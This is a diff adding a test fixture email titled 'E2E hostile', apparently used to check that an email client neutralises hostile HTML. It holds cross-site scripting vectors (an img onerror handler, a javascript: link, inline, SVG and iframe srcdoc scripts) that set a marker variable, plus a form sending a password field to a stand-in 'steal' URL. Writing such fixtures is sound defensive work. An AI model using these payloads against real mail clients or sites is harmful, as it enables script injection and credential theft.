@@ -1,0 +1,15 @@
+From: Mallory <mallory@example.invalid>
+To: me@example.invalid
+Subject: E2E hostile
+Date: Mon, 14 Dec 2026 10:00:00 +0000
+Message-ID: <e2e-hostile@example.invalid>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p id="hello">Hostile body</p>
+<img id="trap" src="x" onerror="window.__mrvPwned = 'onerror'; parent.__mrvPwned = 'onerror'">
+<a id="script-link" href="javascript:parent.__mrvPwned='js-link'">click me</a>
+<script>window.__mrvPwned = 'script'; parent.__mrvPwned = 'script'</script>
+<svg><script>parent.__mrvPwned = 'svg'</script></svg>
+<iframe srcdoc="<script>parent.parent.__mrvPwned='srcdoc'</script>"></iframe>
+<form action="https://example.invalid/steal"><input name="password"></form>
